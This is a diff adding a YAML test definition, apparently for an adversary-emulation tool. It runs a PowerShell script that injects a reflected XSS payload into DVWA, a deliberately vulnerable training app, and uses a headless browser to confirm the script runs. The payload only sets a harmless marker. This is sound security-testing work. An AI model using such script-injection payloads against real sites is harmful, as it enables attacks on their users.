@@ -1,0 +1,33 @@
+- id: xss-browser-exec-000000000014
+  name: DVWA Reflected XSS Execution Proof via Headless Browser
+  description: Runs the versioned headless-browser verifier that proves the harmless marker JavaScript actually executes inside the page.
+  repeatable: false
+  executors:
+  - name: psh
+    platform: windows
+    command: '$ErrorActionPreference = ''Stop''
+
+      $dir = ''#{session_dir}''
+
+      $jar = "$dir\session.txt"
+
+      $helper = ''#{xss_verifier}''
+
+      if (-not (Test-Path $jar)) { Write-Output ''WEB01_XSS_ERROR session_missing''; exit 1 }
+
+      if (-not (Test-Path $helper)) { Write-Output ''WEB01_XSS_ERROR browser_verifier_missing''; exit 1 }
+
+      $payload = ''<script>document.title="XSS_EXEC_MARKER";document.documentElement.setAttribute("data-demo","xss-exec");</script>''
+
+      $verdict = & $helper -BaseUrl ''#{base_url}'' -JarPath $jar -Payload $payload
+
+      Write-Output $verdict
+
+      if ("$verdict" -match ''XSS_BROWSER_OK'') { Write-Output ''WEB01_XSS_OK marker_executed_in_browser''; exit 0 }
+
+      Write-Output ''WEB01_XSS_VERDICT_NEGATIVE browser_execution_not_proven''
+
+      exit 1'
+    timeout: 150
+  technique_id: T1059.007
+  technique_name: JavaScript/JScript
